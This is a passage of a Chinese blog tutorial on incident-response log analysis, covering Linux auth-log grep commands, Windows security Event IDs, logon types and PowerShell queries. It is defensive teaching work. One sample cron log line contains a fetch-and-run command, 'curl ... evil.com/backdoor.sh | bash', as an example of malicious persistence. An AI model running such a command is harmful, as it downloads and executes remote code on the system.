+<li>sed：流编辑器，替换、删除、截取行<ul>
+<li><code>s/A/B/g</code>：替换，g 代表一行内全部替换</li>
+<li><code>-n</code>：静默，只输出匹配行</li>
+<li><code>p</code>：打印</li>
+<li><code>d</code>：删除行</li>
+</ul>
+</li>
+<li>sort：排序<ul>
+<li><code>-r</code>：倒序</li>
+<li><code>-n</code>：按数字排序</li>
+</ul>
+</li>
+<li>uniq：去重、计数（一般先 sort）<ul>
+<li><code>-c</code>：统计重复次数</li>
+<li><code>-u</code>：只保留唯一行</li>
+</ul>
+</li>
+<li>wc：计数<ul>
+<li><code>-l</code>：统计行数</li>
+</ul>
+</li>
+</ul>
+<h3 id="例一：找出爆破我-SSH-的攻击者-IP，并按次数排序"><a href="#例一：找出爆破我-SSH-的攻击者-IP，并按次数排序" class="headerlink" title="例一：找出爆破我 SSH 的攻击者 IP，并按次数排序"></a>例一：找出爆破我 SSH 的攻击者 IP，并按次数排序</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># CentOS</span></span><br><span class="line">grep <span class="string">&quot;Failed password&quot;</span> /var/log/secure | awk <span class="string">&#x27;&#123;print $11&#125;&#x27;</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -nr | <span class="built_in">head</span> -n 10</span><br><span class="line"><span class="comment"># Ubuntu</span></span><br><span class="line">grep <span class="string">&quot;Failed password&quot;</span> /var/log/auth.log | awk <span class="string">&#x27;&#123;print $11&#125;&#x27;</span> | <span class="built_in">sort</span> | <span class="built_in">uniq</span> -c | <span class="built_in">sort</span> -nr | <span class="built_in">head</span> -n 10</span><br></pre></td></tr></table></figure>
+
+<p>正则匹配登录成功 &#x2F; 失败记录：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">egrep -n <span class="string">&#x27;failed|Accepted&#x27;</span> /var/log/secure</span><br></pre></td></tr></table></figure>
+
+<h3 id="例二：查看有没有人成功登录了系统（重点看登录时间和来源-IP）"><a href="#例二：查看有没有人成功登录了系统（重点看登录时间和来源-IP）" class="headerlink" title="例二：查看有没有人成功登录了系统（重点看登录时间和来源 IP）"></a>例二：查看有没有人成功登录了系统（重点看登录时间和来源 IP）</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 直接看成功记录</span></span><br><span class="line">grep <span class="string">&quot;Accepted&quot;</span> /var/log/secure</span><br><span class="line"><span class="comment"># 使用 last 命令查看近期登录历史</span></span><br><span class="line">last -n 20</span><br><span class="line"><span class="comment"># 使用 lastb 命令查看失败的登录记录</span></span><br><span class="line">lastb -n 20</span><br></pre></td></tr></table></figure>
+
+<h3 id="例三：排查是否有异常用户的创建"><a href="#例三：排查是否有异常用户的创建" class="headerlink" title="例三：排查是否有异常用户的创建"></a>例三：排查是否有异常用户的创建</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 攻击者常创建 UID 为 0 的隐藏 root 用户</span></span><br><span class="line">grep <span class="string">&quot;useradd&quot;</span> /var/log/secure</span><br><span class="line"><span class="comment"># 检查当前系统 UID 为 0 的用户</span></span><br><span class="line">awk -F: <span class="string">&#x27;$3==0 &#123;print $1&#125;&#x27;</span> /etc/passwd</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="攻击场景与日志特征"><a href="#攻击场景与日志特征" class="headerlink" title="攻击场景与日志特征"></a>攻击场景与日志特征</h2><p>例举识别以下三类攻击：</p>
+<h3 id="SSH-暴力破解"><a href="#SSH-暴力破解" class="headerlink" title="SSH 暴力破解"></a>SSH 暴力破解</h3><ul>
+<li><strong>特征</strong>：大量来自同一 IP 的 <code>Failed password</code> 记录，随后如果爆破成功，会紧跟一条 <code>Accepted password</code>。</li>
+<li><strong>日志样例</strong>：<ul>
+<li>失败：<code>Failed password for root from 192.168.1.100 port 54321 ssh2</code></li>
+<li>成功：<code>Accepted password for root from 192.168.1.100 port 54322 ssh2</code></li>
+</ul>
+</li>
+</ul>
+<blockquote>
+<p>如果你发现一台服务器的 <code>/var/log/secure</code> 里，某个 IP 有 1000 次 <code>Failed password</code>，但最后没有 <code>Accepted</code>，怎么判？</p>
+<p><strong>回答</strong>（攻防视角）：这属于典型的 SSH 暴力破解行为。</p>
+<ol>
+<li>首先，攻击未成功，属于<strong>未遂事件</strong>。</li>
+<li>防护措施：我会提取这个源 IP，交给防火墙或 WAF 进行<strong>封禁（拉黑）</strong>。</li>
+<li>排查主机：虽然是未遂，但为了保险，我会用 <code>ps -aux</code> 和 <code>netstat -antp</code> 看是否有异常进程和对外连接，排查是否在其他端口或服务被攻破。</li>
+<li>加固建议：建议客户修改 SSH 默认端口（22改其他），禁用 root 直接登录，使用密钥认证，并配置 Fail2Ban 等防爆破软件。”</li>
+</ol>
+</blockquote>
+<h3 id="异常提权"><a href="#异常提权" class="headerlink" title="异常提权"></a>异常提权</h3><ul>
+<li><strong>特征</strong>：普通用户突然执行了 <code>sudo su</code> 或 <code>sudo -i</code> 切换到 root，或者执行了危险命令。</li>
+<li><strong>日志样例</strong>：<code>sudo: user1 : TTY=pts/0 ; PWD=/home/user1 ; USER=root ; COMMAND=/bin/bash</code></li>
+</ul>
+<h3 id="恶意持久化-定时任务"><a href="#恶意持久化-定时任务" class="headerlink" title="恶意持久化 (定时任务)"></a>恶意持久化 (定时任务)</h3><ul>
+<li><strong>特征</strong>：<code>/var/log/cron</code> 中出现奇怪的执行记录，比如执行 <code>curl</code> 下载外网文件、执行 <code>/tmp/xxx.sh</code> 等。</li>
+<li><strong>日志样例</strong>：<code>CROND[12345]: (root) CMD (curl -s http://evil.com/backdoor.sh | bash)</code></li>
+</ul>
+<h1 id="Windows-日志分析"><a href="#Windows-日志分析" class="headerlink" title="Windows 日志分析"></a>Windows 日志分析</h1><p>在安全运营和应急响应中，Windows 日志分析通常比 Linux 更让人头疼，因为它极其庞大，且高度依赖对 <strong>Event ID（事件 ID）</strong> 的死记硬背。</p>
+<p>Windows 日志分析的主战场是 <strong>“ 事件查看器 (Event Viewer) ”</strong> 下的 <strong>“ Windows 日志 ”</strong>，核心分为三大类：**安全 (Security)<strong>、</strong>系统 (System)<strong>、</strong>应用 (Application)**。</p>
+<h2 id="核心日志分类与文件位置"><a href="#核心日志分类与文件位置" class="headerlink" title="核心日志分类与文件位置"></a>核心日志分类与文件位置</h2><h3 id="安全日志-Security-evtx"><a href="#安全日志-Security-evtx" class="headerlink" title="安全日志 (Security.evtx)"></a>安全日志 (Security.evtx)</h3><ul>
+<li><strong>地位</strong>：<strong>重中之重</strong>。记录登录、注销、权限变更、对象访问、进程创建等一切与安全相关的行为。</li>
+<li><strong>记录内容</strong>：记录系统的安全审计事件，包含各种类型的登录日志、对象访问日志、进程追踪日志、特权使用、帐号管理、策略变更、系统事件。安全日志也是调查取证中最常用到的日志。默认设置下，安全性日志是关闭的，管理员可以使用组策略来启动安全性日志，或者在注册表中设置审核策略，以便当安全性日志满后使系统停止响应。</li>
+<li><strong>文件位置</strong>：<code>C:\Windows\System32\winevt\Logs\Security.evtx</code></li>
+</ul>
+<h3 id="系统日志-System-evtx"><a href="#系统日志-System-evtx" class="headerlink" title="系统日志 (System.evtx)"></a>系统日志 (System.evtx)</h3><ul>
+<li><strong>地位</strong>：核心排查区。</li>
+<li><strong>记录内容</strong>：Windows 系统组件、驱动程序的运行状态，服务启动&#x2F;停止（如安装恶意服务）。</li>
+<li><strong>文件位置</strong>：<code>C:\Windows\System32\winevt\Logs\System.evtx</code></li>
+</ul>
+<h3 id="应用日志-Application-evtx"><a href="#应用日志-Application-evtx" class="headerlink" title="应用日志 (Application.evtx)"></a>应用日志 (Application.evtx)</h3><ul>
+<li><strong>地位</strong>：特定应用的记录（如数据库、Web 服务的崩溃日志）。</li>
+<li><strong>记录内容</strong>：包含由应用程序或系统程序记录的事件，主要记录程序运行方面的事件，例如数据库程序可以在应用程序日志中记录文件错误，程序开发人员可以自行决定监视哪些事件。如果某个应用程序出现崩溃情况，那么我们可以从程序事件日志中找到相应的记录，也许会有助于你解决问题。 </li>
+<li><strong>文件位置</strong>：<code>C:\Windows\System32\winevt\Logs\Application.evtx</code></li>
+</ul>
+<h3 id="PowerShell-日志"><a href="#PowerShell-日志" class="headerlink" title="PowerShell 日志"></a>PowerShell 日志</h3><ul>
+<li><strong>地位</strong>：高级攻击者最爱用的工具。</li>
+<li><strong>位置</strong>：<code>应用程序和服务日志 -&gt; Microsoft -&gt; Windows -&gt; PowerShell -&gt; Operational</code>。重点看 <code>4103</code>（模块日志）和 <code>4104</code>（脚本块日志）。</li>
+</ul>
+<h2 id="审核策略与事件查看器"><a href="#审核策略与事件查看器" class="headerlink" title="审核策略与事件查看器"></a>审核策略与事件查看器</h2><h3 id="审核策略"><a href="#审核策略" class="headerlink" title="审核策略"></a>审核策略</h3><p>Windows Server 2008 R2 系统的审核功能在默认状态下并没有启用 ，建议开启审核策略，若日后系统出现故障、安全事故则可以查看系统的日志文件，排除故障，追查入侵者的信息等。</p>
+<p>PS：默认状态下，也会记录一些简单的日志，日志默认大小20M</p>
+<p><strong>设置1</strong>：开始 → 管理工具 → 本地安全策略 → 本地策略 → 审核策略，配置操作；</p>
+<p><strong>设置2</strong>：设置合理的日志属性，即日志最大大小、事件覆盖阀值等。</p>
+<h3 id="事件查看器（查看系统日志方法）"><a href="#事件查看器（查看系统日志方法）" class="headerlink" title="事件查看器（查看系统日志方法）"></a>事件查看器（查看系统日志方法）</h3><p>Win+R，输入“eventvwr.msc”，回车运行，打开“事件查看器”。</p>
+<p>中间板块是所有事件的记录，点击指定事件可以在下方栏目查看事件的具体信息，右侧是对事件的操作，包括筛选日志，查看事件属性等</p>
+<p>可以直接分析左侧(包括应用程序、安全、Setup、系统、事件)也可以导出应用程序日志、安全日志、系统日志，利用 Log Parser 进行分析。</p>
+<h2 id="常见的Windows事件ID"><a href="#常见的Windows事件ID" class="headerlink" title="常见的Windows事件ID"></a>常见的Windows事件ID</h2><h3 id="用户操作事件id"><a href="#用户操作事件id" class="headerlink" title="用户操作事件id"></a>用户操作事件id</h3><ul>
+<li>1102-清理审计日志</li>
+<li>1105-自动备份事件日志</li>
+<li><strong>4624-帐户已成功登录</strong></li>
+<li><strong>4625-帐户登录失败</strong></li>
+<li><strong>4634-帐户被注销包括锁屏</strong></li>
+<li><strong>4647-用户发起注销</strong></li>
+<li>4648-使用显式凭据尝试登录</li>
+<li>4649-检测到重播攻击</li>
+<li>4657-修改注册表值</li>
+<li>4665-尝试创建应用程序客户端上下文。</li>
+<li>4666-应用程序尝试了一个操作</li>
+<li>4670-对象的权限已更改</li>
+<li><strong>4672-给新登录分配特权</strong></li>
+<li>4674-尝试对特权对象执行操作</li>
+<li><strong>4688-创建了新进程</strong></li>
+<li>4692-尝试备份数据保护主密钥</li>
+<li>4696-主要令牌已分配给进程</li>
+<li><strong>4697-添加（安装）服务</strong></li>
+</ul>
+<p><strong>计划任务事件id</strong></p>
+<ul>
+<li>4698-已创建计划任务</li>
+<li>4699-计划任务已删除</li>
+<li>4700-已启用计划任务</li>
+<li>4701-计划任务已禁用</li>
+<li>4702-计划任务已更新</li>
+<li>4703-令牌权已经调整</li>
+<li>4704-已分配用户权限</li>
+<li>4705-用户权限已被删除</li>
+<li>4706-为域创建了新的信任</li>
+<li>4707-已删除对域的信任</li>
+<li>4709-IPsec服务已启动</li>
+<li>4710-IPsec服务已禁用</li>
+<li>4713-Kerberos策略已更改</li>
+<li>4717-系统安全访问权限已授予帐户</li>
+<li>4718-系统安全访问已从帐户中删除</li>
+<li>4719-系统审核策略已更改</li>
+<li><strong>4720-已创建用户帐户</strong></li>
+<li>4722-用户帐户已启用</li>
+<li>4723-尝试更改帐户的密码</li>
+<li>4724-尝试重置帐户密码</li>
+<li>4725-用户帐户已被禁用</li>
+<li><strong>4726-用户帐户已删除</strong></li>
+<li>4727-已创建启用安全性的全局组</li>
+<li><strong>4728-已将成员添加到启用安全性的全局组中</strong></li>
+<li>4729-成员已从启用安全性的全局组中删除</li>
+<li>4730-已删除启用安全性的全局组</li>
+<li>4731-已创建启用安全性的本地组</li>
+<li><strong>4732-已将成员添加到启用安全性的本地组</strong></li>
+<li>4733-成员已从启用安全性的本地组中删除</li>
+<li>4734-已删除已启用安全性的本地组</li>
+<li>4735-已启用安全性的本地组已更改</li>
+<li>4737-启用安全性的全局组已更改</li>
+<li>4738-用户帐户已更改</li>
+<li>4740-用户帐户已被锁定</li>
+<li>4741-已创建计算机帐户</li>
+<li>4742-计算机帐户已更改</li>
+<li>4743-计算机帐户已删除</li>
+<li>4744-已创建禁用安全性的本地组</li>
+<li>4745-已禁用安全性的本地组已更改</li>
+<li>4746-已将成员添加到已禁用安全性的本地组</li>
+<li>4747-已从安全性已禁用的本地组中删除成员</li>
+<li>4756-已将成员添加到启用安全性的通用组中</li>
+<li>4765-SID历史记录已添加到帐户中</li>
+<li>4767-用户帐户已解锁</li>
+<li>4768-请求了Kerberos身份验证票证（TGT）</li>
+<li>4769-请求了Kerberos服务票证</li>
+<li>4770-更新了Kerberos服务票证</li>
+<li>4774-已映射帐户以进行登录</li>
+<li>4775-无法映射帐户以进行登录</li>
+<li>4776-域控制器尝试验证帐户的凭据</li>
+<li>4777-域控制器无法验证帐户的凭据</li>
+<li>4778-会话重新连接到Window Station</li>
+<li>4782-密码哈希帐户被访问</li>
+<li>4794-尝试设置目录服务还原模式管理员密码</li>
+<li>4797-试图查询帐户是否存在空白密码</li>
+<li>4798-枚举了用户的本地组成员身份。</li>
+<li>4799-已枚举启用安全性的本地组成员身份</li>
+<li>4800-工作站已锁定</li>
+<li>4801-工作站已解锁</li>
+<li>4802-屏幕保护程序被调用</li>
+</ul>
+<p><strong>域相关事件id</strong></p>
+<ul>
+<li>4820-Kerberos票证授予票证（TGT）被拒绝，因为该设备不符合访问控制限制</li>
+<li>4821-Kerberos服务票证被拒绝，因为用户，设备或两者都不符合访问控制限制</li>
+<li>4822-NTLM身份验证失败，因为该帐户是受保护用户组的成员</li>
+<li>4823-NTLM身份验证失败，因为需要访问控制限制</li>
+<li>4825-用户被拒绝访问远程桌面。默认情况下，仅当用户是Remote Desktop Users组或Administrators组的成员时才允许用户进行连接</li>
+</ul>
+<p><strong>防火墙策略事件id</strong></p>
+<ul>
+<li>4946-已对Windows防火墙例外列表进行了更改。增加了一条规则</li>
+<li>4947-已对Windows防火墙例外列表进行了更改。规则被修改了</li>
+<li>4948-已对Windows防火墙例外列表进行了更改。规则已删除</li>
+<li>5024-Windows防火墙服务已成功启动</li>
+<li>5025-Windows防火墙服务已停止</li>
+</ul>
+<p><strong>目录服务事件id</strong></p>
+<ul>
+<li>5137-已创建目录服务对象</li>
+<li>5140-访问了网络共享对象</li>
+<li>5142-添加了网络共享对象。</li>
+<li>5145-检查网络共享对象以查看是否可以向客户端授予所需的访问权限</li>
+<li>5156-Windows筛选平台允许连接 5157-Windows筛选平台已阻止连接</li>
+<li><strong>事件ID 7045 - 系统中安装了服务</strong></li>
+</ul>
+<h3 id="登录成功事件类型"><a href="#登录成功事件类型" class="headerlink" title="登录成功事件类型"></a>登录成功事件类型</h3><p>每个成功登录的事件都会标记一个登录类型，不同登录类型代表不同的方式：</p>
+<table>
+<thead>
+<tr>
+<th align="left">登录类型</th>
+<th>描述</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">2</td>
+<td>交互式登录（Interactive）</td>
+<td>用户在本地进行登录。</td>
+</tr>
+<tr>
+<td align="left">3</td>
+<td>网络（Network）</td>
+<td>最常见的情况就是连接到共享文件夹或共享打印机时。</td>
+</tr>
+<tr>
+<td align="left">4</td>
+<td>批处理（Batch）</td>
+<td>通常表明某计划任务启动。</td>
+</tr>
+<tr>
+<td align="left">5</td>
+<td>服务（Service）</td>
+<td>每种服务都被配置在某个特定的用户账号下运行。</td>
+</tr>
+<tr>
+<td align="left">7</td>
+<td>解锁（Unlock）</td>
+<td>屏保解锁。</td>
+</tr>
+<tr>
+<td align="left">8</td>
+<td>网络明文（NetworkCleartext）</td>
+<td>登录的密码在网络上是通过明文传输的，如FTP。</td>
+</tr>
+<tr>
+<td align="left">9</td>
+<td>新凭证（NewCredentials）</td>
+<td>使用带&#x2F;Netonly参数的RUNAS命令运行一个程序。</td>
+</tr>
+<tr>
+<td align="left">10</td>
+<td>远程交互，（RemoteInteractive）</td>
+<td>通过终端服务、远程桌面或远程协助访问计算机。</td>
+</tr>
+<tr>
+<td align="left">11</td>
+<td>缓存交互（CachedInteractive）</td>
+<td>以一个域用户登录而又没有域控制器可用</td>
+</tr>
+</tbody></table>
+<h2 id="实例排查"><a href="#实例排查" class="headerlink" title="实例排查"></a>实例排查</h2><p>假设（攻击者）通过 Web RCE 打进了内网，你通常会做以下操作，防守方可以在对应位置抓到你：</p>
+<p>攻击者想反弹 Shell &#x2F; 执行命令</p>
+<ul>
+<li><strong>痕迹</strong>：<code>4688</code> 进程创建日志中，出现 <code>powershell.exe</code>、<code>cmd.exe</code>、<code>wmic.exe</code>，且带有奇怪的参数（如编码执行 <code>-enc</code>）。</li>
+</ul>
+<p>攻击者想开个远程桌面（RDP）连进去</p>
+<ul>
+<li><strong>痕迹</strong>：<code>Security</code> 日志中出现大量 <code>4625</code>（爆破失败），随后出现 <code>4624</code>（登录成功，<strong>Logon Type &#x3D; 10</strong>）。</li>
+</ul>
+<p>攻击者想留个后门账户或服务</p>
+<ul>
+<li><strong>痕迹</strong>：<code>4720</code>（建号），紧接着 <code>4732</code>（加管理员组）。或者 <code>System</code> 日志中出现 <code>7045</code>（安装新服务，指向 <code>C:\Temp\xxx.exe</code>）。</li>
+</ul>
+<p>攻击者想用 Mimikatz 抓密码</p>
+<ul>
+<li><strong>痕迹</strong>：如果是非正常时间段的 <code>lsass.exe</code> 内存读取（需要更高级的审计策略，如 Sysmon 中的 Event ID 10），或者在 <code>4688</code> 中看到了 <code>mimikatz.exe</code>。</li>
+</ul>
+<h2 id="实战排查命令与工具"><a href="#实战排查命令与工具" class="headerlink" title="实战排查命令与工具"></a>实战排查命令与工具</h2><p>用 PowerShell 效率最高：</p>
+<p><strong>1. 查 RDP 登录成功记录（Type 10）</strong></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Get-WinEvent</span> <span class="literal">-FilterHashtable</span> <span class="selector-tag">@</span>&#123;LogName=<span class="string">&#x27;Security&#x27;</span>; ID=<span class="number">4624</span>&#125; | <span class="built_in">Where-Object</span> &#123;<span class="variable">$_</span>.Message <span class="operator">-match</span> <span class="string">&quot;登录类型:\s+10&quot;</span>&#125; | <span class="built_in">Select-Object</span> TimeCreated, Message</span><br></pre></td></tr></table></figure>
+
+<p><strong>2. 查最近创建的用户</strong></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Get-WinEvent</span> <span class="literal">-FilterHashtable</span> <span class="selector-tag">@</span>&#123;LogName=<span class="string">&#x27;Security&#x27;</span>; ID=<span class="number">4720</span>&#125; | <span class="built_in">Select-Object</span> TimeCreated, Message</span><br></pre></td></tr></table></figure>
+
+<p><strong>3. 查最近安装的可疑服务</strong></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Get-WinEvent</span> <span class="literal">-FilterHashtable</span> <span class="selector-tag">@</span>&#123;LogName=<span class="string">&#x27;System&#x27;</span>; ID=<span class="number">7045</span>&#125; | <span class="built_in">Select-Object</span> TimeCreated, Message</span><br></pre></td></tr></table></figure>
+
+<p><strong>4. 进阶神器：Sysmon</strong><br>Windows 自带的日志粒度太粗（比如看不到网络连接）。实战中建议学习 **Sysmon (System Monitor)**。它是微软官方出的工具，能记录：</p>
+<ul>
+<li><strong>Event ID 1</strong>：进程创建（带完整哈希和父进程）。</li>
+<li><strong>Event ID 3</strong>：网络连接（谁连了哪个 IP 的哪个端口）。</li>
+<li><strong>Event ID 11</strong>：文件创建（看木马落盘）。</li>
+</ul>
+<h2 id="工具"><a href="#工具" class="headerlink" title="工具"></a>工具</h2><p>可见：<a target="_blank" rel="noopener" href="https://bypass007.github.io/Emergency-Response-Notes/LogAnalysis/%E7%AC%AC1%E7%AF%87%EF%BC%9AWindow%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90.html">第1篇:Window日志分析 · 应急响应实战笔记</a></p>
+<h3 id="Log-Parser"><a href="#Log-Parser" class="headerlink" title="Log Parser"></a>Log Parser</h3><p>Log Parser（是微软公司出品的日志分析工具，它功能强大，使用简单，可以分析基于文本的日志文件、XML 文件、CSV（逗号分隔符）文件，以及操作系统的事件日志、注册表、文件系统、Active Directory。它可以像使用 SQL 语句一样查询分析这些数据，甚至可以把分析结果以各种图表的形式展现出来。</p>
+<p>Log Parser 2.2下载地址：<a target="_blank" rel="noopener" href="https://www.microsoft.com/en-us/download/details.aspx?id=24659">https://www.microsoft.com/en-us/download/details.aspx?id=24659</a></p>
+<p>Log Parser 使用示例：<a target="_blank" rel="noopener" href="https://mlichtenberg.wordpress.com/2011/02/03/log-parser-rocks-more-than-50-examples/">https://mlichtenberg.wordpress.com/2011/02/03/log-parser-rocks-more-than-50-examples/</a></p>
+<h3 id="LogParser-Lizard"><a href="#LogParser-Lizard" class="headerlink" title="LogParser Lizard"></a>LogParser Lizard</h3><p>对于GUI环境的Log Parser Lizard，其特点是比较易于使用，甚至不需要记忆繁琐的命令，只需要做好设置，写好基本的SQL语句，就可以直观的得到结果。</p>
+<p>下载地址：<a target="_blank" rel="noopener" href="http://www.lizard-labs.com/log_parser_lizard.aspx">http://www.lizard-labs.com/log_parser_lizard.aspx</a></p>
+<p>依赖包：Microsoft .NET Framework 4 .5，下载地址：<a target="_blank" rel="noopener" href="https://www.microsoft.com/en-us/download/details.aspx?id=42642">https://www.microsoft.com/en-us/download/details.aspx?id=42642</a></p>
+<h4 id="Event-Log-Explorer"><a href="#Event-Log-Explorer" class="headerlink" title="Event Log Explorer"></a>Event Log Explorer</h4><p>Event Log Explorer是一款非常好用的Windows日志分析工具。可用于查看，监视和分析跟事件记录，包括安全，系统，应用程序和其他微软Windows 的记录被记载的事件，其强大的过滤功能可以快速的过滤出有价值的信息。</p>
+<p>下载地址：<a target="_blank" rel="noopener" href="https://event-log-explorer.en.softonic.com/">https://event-log-explorer.en.softonic.com/</a></p>
+<h1 id="PS：Syslog-和-Windows-Event-Log"><a href="#PS：Syslog-和-Windows-Event-Log" class="headerlink" title="PS：Syslog 和 Windows Event Log"></a>PS：Syslog 和 Windows Event Log</h1><p><strong>Syslog</strong></p>
+<ul>
+<li>它是一套<strong>日志协议 &#x2F; 标准格式</strong>，不是 Linux 专属。</li>
+<li>Linux 常用 syslog 机制输出日志（rsyslog、syslog-ng）；网络设备（防火墙、交换机）、部分应用、甚至一些 Windows 程序也可以把日志发送成 syslog。</li>
+<li>Linux 本地还有其他日志来源，不一定走 syslog（systemd journald 就是另一套）。</li>
+</ul>
+<p><strong>Windows Event Log（Windows 事件日志）</strong></p>
+<ul>
+<li>它是 Windows 原生的日志体系，Windows 系统核心日志都存在这里（安全、系统、应用程序日志）。</li>
+<li>但不等于 Windows 上所有日志：Web 服务、业务软件、数据库可以输出独立日志文件，不属于 Event Log；Windows 也可以转发日志为 syslog 发给 SIEM。</li>
+</ul>
+<p>总结：</p>
+<ul>
+<li>Linux 大多用 syslog，但 syslog ≠ Linux 日志；</li>
+<li>Windows Event Log 是 Windows 自带的系统事件日志，不等于 Windows 全部日志。</li>
+</ul>
+<h1 id="参考："><a href="#参考：" class="headerlink" title="参考："></a>参考：</h1><p><a target="_blank" rel="noopener" href="https://bypass007.github.io/Emergency-Response-Notes/LogAnalysis/">第二章：日志分析 · 应急响应实战笔记</a></p>
+<p><a target="_blank" rel="noopener" href="https://wanth3f1ag.top/posts/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94%EF%BC%88%E6%8C%81%E7%BB%AD%E6%9B%B4%E6%96%B0%EF%BC%89/#%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90%E6%8A%80%E5%B7%A7">应急响应日志分析汇总（持续更新） | root@wanth3f1ag</a></p>
+<p>Windows 日志分析的其他文章：</p>
+<p><a target="_blank" rel="noopener" href="https://mp.weixin.qq.com/s/ige5UO8WTuOOO3yRw-LeqQ">https://mp.weixin.qq.com/s/ige5UO8WTuOOO3yRw-LeqQ</a></p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a target="_blank" rel="noopener" href="http://www.baidu.com">Teaaa</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://example.com/LogAnalysis/">http://example.com/LogAnalysis/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://example.com" target="_blank">choco</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90/">日志分析</a><a class="post-meta__tags" href="/tags/%E5%AE%89%E5%85%A8%E8%BF%90%E8%90%A5/">安全运营</a></div><div class="post-share"><div class="social-share" data-image="/img/head.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/waf/" title="WAF、IDS/IPS、EDR、SIEM的基本工作原理学习"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">WAF、IDS/IPS、EDR、SIEM的基本工作原理学习</div></div><div class="info-2"><div class="info-item-1">安全设备原理与告警研判 学英语：  WAF：Web Application Firewall，Web 应用防火墙 IDS：Intrusion Detection System，入侵检测系统 IPS：Intrusion Prevention System，入侵防御系统 EDR：Endpoint Detection and Response，终端检测与响应 SIEM：Security Information and Event Management，安全信息与事件管理   WAF 与防火墙的区别之前学 Web 漏洞的时候，经常遇见说什么绕过防火墙什么绕过 WAF ，其实当时挺混淆的，只知道是个监测拦截的东西，现在来对比一下防火墙和 WAF 有什么区别？ 形象一点的比喻就是：防火墙是网络边界的“大门保安”，负责基于IP和端口控制“谁能进来”；而WAF是Web应用的“贴身保镖”，负责检查进来的“人”具体在做什么，专门拦截针对网站应用层的攻击。 核心差异对比   对比维度 防火墙 WAF（Web应用防火墙）    防护层级 网络层、传输层（L3&#x2F;L4） 应用层（L7）   防护对...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/waf/" title="WAF、IDS&#x2F;IPS、EDR、SIEM的基本工作原理学习"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-09</div><div class="info-item-2">WAF、IDS&#x2F;IPS、EDR、SIEM的基本工作原理学习</div></div><div class="info-2"><div class="info-item-1">安全设备原理与告警研判 学英语：  WAF：Web Application Firewall，Web 应用防火墙 IDS：Intrusion Detection System，入侵检测系统 IPS：Intrusion Prevention System，入侵防御系统 EDR：Endpoint Detection and Response，终端检测与响应 SIEM：Security Information and Event Management，安全信息与事件管理   WAF 与防火墙的区别之前学 Web 漏洞的时候，经常遇见说什么绕过防火墙什么绕过 WAF ，其实当时挺混淆的，只知道是个监测拦截的东西，现在来对比一下防火墙和 WAF 有什么区别？ 形象一点的比喻就是：防火墙是网络边界的“大门保安”，负责基于IP和端口控制“谁能进来”；而WAF是Web应用的“贴身保镖”，负责检查进来的“人”具体在做什么，专门拦截针对网站应用层的攻击。 核心差异对比   对比维度 防火墙 WAF（Web应用防火墙）    防护层级 网络层、传输层（L3&#x2F;L4） 应用层（L7）   防护对...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Teaaa</div><div class="author-info-description">一万年太久只争朝夕</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">47</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">30</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div 